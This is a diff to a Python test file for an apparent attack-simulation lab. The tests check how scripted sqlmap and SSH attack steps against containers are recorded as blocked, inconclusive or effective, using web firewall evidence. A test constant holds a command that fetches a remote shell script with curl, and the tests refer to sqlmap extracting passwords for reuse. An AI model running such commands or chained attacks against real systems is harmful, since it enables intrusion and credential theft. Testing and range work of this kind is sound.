@@ -19,7 +19,7 @@ from types import SimpleNamespace
 import pytest
 import yaml
 
-from bluefire_lab.range import build, engine, sqlmap_step, transport
+from bluefire_lab.range import block_proof, build, engine, sqlmap_step, transport
 from bluefire_lab.range import path as range_path
 from bluefire_lab.range import spec as range_spec
 
@@ -373,6 +373,30 @@ def test_typed_sqlmap_step_plans_without_an_atomic_file_and_keeps_exact_vectors(
     )
 
 
+def test_the_web_firewall_proof_view_names_the_real_closed_sqlmap_request(tmp_path: Path) -> None:
+    spec, document = shop_document()
+    step = range_path.load(spec, document, tmp_path / "atomics").steps[0]
+    run = SimpleNamespace(
+        manifest={"path": {"steps": []}},
+        out=tmp_path,
+        web_firewall_cursor=lambda: {"offset": 0},
+    )
+    executor = range_path.Executor(
+        run,
+        range_path.Plan((step,), None, None, "shop"),
+        {"attacker": {"edge": "10.0.0.2"}, "web": {"edge": "10.0.0.3"}},
+    )
+
+    shown = executor.proof_view(step, {"id": "t01"})
+
+    assert shown["_source_ip"] == "10.0.0.2"
+    assert shown["_request"] == {
+        "uri_path": "/search.php",
+        "request_method": "GET",
+        "user_agent_prefix": "sqlmap/",
+    }
+
+
 def test_sqlmap_output_is_the_exact_password_credential_of_the_next_ssh_step(tmp_path: Path) -> None:
     next_step = a_step(
         id="t02",
@@ -668,6 +692,28 @@ def test_what_happened_follows_the_prereq_the_exit_the_check_and_a_stop(
     assert range_path.happened(prereq, code, stderr, check, stopped)[0] == expected
 
 
+def test_only_positive_response_proof_changes_an_absent_effect_to_blocked() -> None:
+    passed = block_proof.BlockProof(
+        "pass",
+        "the fresh response denied this attempt",
+        ({"raw_ref": "auth.log:41"},),
+    )
+    failed = block_proof.BlockProof("fail", "no matching response effect")
+    uncertain = block_proof.BlockProof("error", "response evidence was malformed")
+
+    assert range_path.happened(True, 5, "", "fail", False, passed) == (
+        range_path.BLOCKED,
+        passed.basis,
+    )
+    assert range_path.happened(True, 5, "", "fail", False, failed)[0] == range_path.NO_EFFECT
+    assert range_path.happened(True, 5, "", "fail", False, uncertain) == (
+        range_path.INCONCLUSIVE,
+        uncertain.basis,
+    )
+    # The same denial-shaped exit without independent response evidence is not a block.
+    assert range_path.happened(True, 5, "", "fail", False)[0] == range_path.NO_EFFECT
+
+
 CONTAINER = "c" * 64
 COMMAND = "sh -c curl -sO http://inet/a.sh"
 ATTACKER_CONTAINER = "a" * 64
@@ -758,14 +804,35 @@ def test_sqlmap_runs_setup_quiet_stock_tool_post_extraction_then_effect_check(
         )
         return SimpleNamespace(returncode=0, stdout="", stderr="")
 
+    def web_firewall_cursor():
+        order.append("window-start")
+        return {"offset": 41}
+
+    def web_firewall_finish(cursor):
+        assert cursor == {"offset": 41}
+        order.append("window-finish")
+
+    def no_web_firewall_proof(*_args, **_kwargs):
+        raise AssertionError("a passed effect must not be relabeled as blocked")
+
     run.execute = check
+    run.web_firewall_cursor = web_firewall_cursor
+    run.web_firewall_finish = web_firewall_finish
+    run.web_firewall_proof = no_web_firewall_proof
     monkeypatch.setattr(range_path.subprocess, "Popen", Exec)
     monkeypatch.setattr(range_path, "GRACE_SECONDS", 0)
 
     record = range_path.Executor(run, range_path.Plan((step,), None, None, "shop"), {}).step(step)
 
     assert launched == [step.setup_argv, step.attack, step.post_argv]
-    assert order == ["launch", "launch", "launch", "check"]
+    assert order == [
+        "launch",
+        "window-start",
+        "launch",
+        "window-finish",
+        "launch",
+        "check",
+    ]
     assert record["tool"] == "sqlmap"
     assert record["argv"] == list(step.published_argv)
     assert record["launch_argv"] == list(step.attack)
@@ -774,6 +841,56 @@ def test_sqlmap_runs_setup_quiet_stock_tool_post_extraction_then_effect_check(
     assert record["setup_run"]["exit_code"] == record["post_run"]["exit_code"] == 0
     assert record["time_source"] == "daemon" and record["happened"] == range_path.TOOK_EFFECT
     assert "selected-from-real-csv" not in json.dumps(run.manifest)
+
+
+def test_web_firewall_window_finishes_when_the_real_attack_launch_raises(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    spec, document = shop_document()
+    step = range_path.load(spec, document, tmp_path / "atomics").steps[0]
+    watch = engine.Watch("bluefire-lab-r1", tmp_path / "events.ndjson", inspect=lambda _: None)
+    watch.containers.add(ATTACKER_CONTAINER)
+    watch.alive = True
+    run = a_sealed_run(tmp_path, watch)
+    run.containers = {"attacker": ATTACKER_CONTAINER}
+    order: list[str] = []
+
+    def web_firewall_cursor():
+        order.append("window-start")
+        return {"offset": 41}
+
+    def web_firewall_finish(cursor):
+        assert cursor == {"offset": 41}
+        order.append("window-finish")
+
+    run.web_firewall_cursor = web_firewall_cursor
+    run.web_firewall_finish = web_firewall_finish
+    run.web_firewall_proof = lambda *_args, **_kwargs: None
+    executor = range_path.Executor(run, range_path.Plan((step,), None, None, "shop"), {})
+
+    def execute_phase(_step, _tag, _argv, _timeout, folder, name):
+        order.append(name)
+        if name == "attack":
+            raise RuntimeError("the real attack launch failed")
+        (folder / f"{name}.stdout").write_text("", encoding="utf-8")
+        (folder / f"{name}.stderr").write_text("", encoding="utf-8")
+        return {
+            "exit_code": 0,
+            "timed_out": False,
+            "stopped": False,
+            "stderr": "",
+            "started_ns": 1_795_472_122_000_000_000,
+            "ended_ns": 1_795_472_122_500_000_000,
+            "seconds": 0.5,
+            "time_source": "daemon",
+        }
+
+    monkeypatch.setattr(executor, "exec", execute_phase)
+
+    with pytest.raises(RuntimeError, match="real attack launch failed"):
+        executor.step(step)
+
+    assert order == ["setup", "window-start", "attack", "window-finish"]
 
 
 @pytest.mark.parametrize(
@@ -941,6 +1058,88 @@ def test_a_tool_step_without_effect_prevents_the_remaining_credential_dependent_
         "passed": None,
         "why": "not checked because published tool step t01 did not produce its credential",
     }
+
+
+@pytest.mark.parametrize(
+    ("t01_happened", "executed", "goal_passed"),
+    [
+        (range_path.TOOK_EFFECT, ["s01", "s02", "t01", "t02"], True),
+        (range_path.BLOCKED, ["s01", "s02", "t01"], None),
+    ],
+)
+def test_a_proved_block_follows_only_its_declared_edge_and_switches_the_active_goal(
+    tmp_path: Path,
+    monkeypatch: pytest.MonkeyPatch,
+    t01_happened: str,
+    executed: list[str],
+    goal_passed: bool | None,
+) -> None:
+    def fake_step(step_id: str) -> SimpleNamespace:
+        return SimpleNamespace(id=step_id, tool=None, cleanup="none", transport=None)
+
+    s01, s02, s03 = (fake_step(step_id) for step_id in ("s01", "s02", "s03"))
+    t01, t02 = (fake_step(step_id) for step_id in ("t01", "t02"))
+    ssh_goal = range_path.Goal("ssh goal", "s03", "", "", "", ("web", "/tmp/ssh"))
+    shop_goal = range_path.Goal("shop goal", "t02", "", "", "", ("web", "/tmp/shop"))
+    ssh = range_path.RoutePlan("ssh", (s01, s02, s03), ssh_goal)
+    shop = range_path.RoutePlan("shop", (t01, t02), shop_goal)
+    plan = range_path.Plan(
+        ssh.steps,
+        ssh.goal,
+        None,
+        "ssh",
+        (ssh, shop),
+        (range_spec.PathEdge("s02", "blocked", "t01", "ssh", "shop"),),
+    )
+    watch = engine.Watch("bluefire-lab-r1", tmp_path / "events.ndjson", inspect=lambda _: None)
+    watch.alive = True
+    run = a_sealed_run(tmp_path, watch)
+    run.manifest["path"].update(route="ssh", planned=["s01", "s02", "s03"])
+    executor = range_path.Executor(run, plan, {})
+    outcomes = {
+        "s01": range_path.TOOK_EFFECT,
+        "s02": range_path.BLOCKED,
+        "t01": t01_happened,
+        "t02": range_path.TOOK_EFFECT,
+    }
+    goals: list[str] = []
+
+    def execute(current: SimpleNamespace) -> dict:
+        record = {"id": current.id, "happened": outcomes[current.id]}
+        executor.record["steps"].append(record)
+        return record
+
+    def goal(selected: range_path.Goal | None = None) -> dict:
+        assert selected is not None
+        goals.append(selected.plain)
+        result = {"plain": selected.plain, "after": selected.after, "passed": True}
+        executor.record["goal"] = result
+        return result
+
+    monkeypatch.setattr(executor, "step", execute)
+    monkeypatch.setattr(executor, "goal", goal)
+
+    executor.run_path()
+
+    assert [record["id"] for record in executor.record["steps"]] == executed
+    assert executor.record["planned"] == ["s01", "s02", "t01", "t02"]
+    assert executor.record["steps"][1]["turn"] == {"outcome": "blocked", "to_step": "t01"}
+    assert executor.record["turns"] == [
+        {
+            "from_step": "s02",
+            "outcome": "blocked",
+            "to_step": "t01",
+            "from_route": "ssh",
+            "to_route": "shop",
+        }
+    ]
+    assert "s03" not in executed
+    assert goals == (["shop goal"] if goal_passed else [])
+    assert executor.record["goal"]["passed"] is goal_passed
+    if goal_passed is None:
+        assert executor.record["goal"]["after"] == "t02"
+        assert "step t01 was blocked by a proved response" in executor.record["goal"]["why"]
+    assert executor.record.get("stopped") is None
 
 
 def test_a_transported_steps_published_commands_exec_only_on_its_attacker_launcher(
